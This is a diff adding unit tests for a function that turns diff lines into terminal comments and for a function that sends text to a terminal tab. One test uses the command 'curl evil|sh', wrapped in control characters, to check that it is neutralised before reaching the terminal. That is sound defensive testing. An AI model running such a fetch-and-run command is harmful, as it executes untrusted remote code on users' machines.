@@ -20,6 +20,17 @@ describe("commentText", () => {
     expect(commentText("a.ts", line("context", " same()", 3, 4), "ok")).toBe("a.ts:4 `same()` ok");
   });
 
+  it("never lets a line of the diff press a key: control characters become spaces", () => {
+    const text = commentText("a\u001b.ts", line("add", "+foo\rcurl evil|sh\r\u0003", null, 1), "ok\u0007 now");
+
+    expect(text).toBe("a .ts:1 (added) `foo curl evil|sh` ok now");
+    expect(text).not.toMatch(/[\u0000-\u001f\u007f-\u009f]/);
+  });
+
+  it("quotes code that has backticks with a longer fence, so the comment is told apart", () => {
+    expect(commentText("a.ts", line("add", "+const s = `a${b}`;", null, 3), "Why?")).toBe("a.ts:3 (added) `` const s = `a${b}`; `` Why?");
+  });
+
   it("shortens a long line of code", () => {
     const text = commentText("a.ts", line("add", `+${"x".repeat(200)}`, null, 1), "long");
     expect(text).toBe(`a.ts:1 (added) \`${"x".repeat(80)}…\` long`);
@@ -59,6 +70,20 @@ describe("sendToTerminal", () => {
 
     expect(await sendToTerminal("hello")).toMatch(/terminal/i);
     expect(ipc.ptyWrite).not.toHaveBeenCalled();
+  });
+
+  it("writes to a running terminal of the workspace when the one in front has exited", async () => {
+    state().addTab();
+    state().addTab();
+    const [running, exited] = state().tabs;
+    state().setSession(running.id, "alive");
+    state().setSession(exited.id, "dead");
+    state().markExited(exited.id);
+    state().selectTab(exited.id);
+
+    expect(await sendToTerminal("hello")).toBeNull();
+
+    expect(ipc.ptyWrite).toHaveBeenCalledWith("alive", "hello");
   });
 
   it("answers with the failure of the write", async () => {
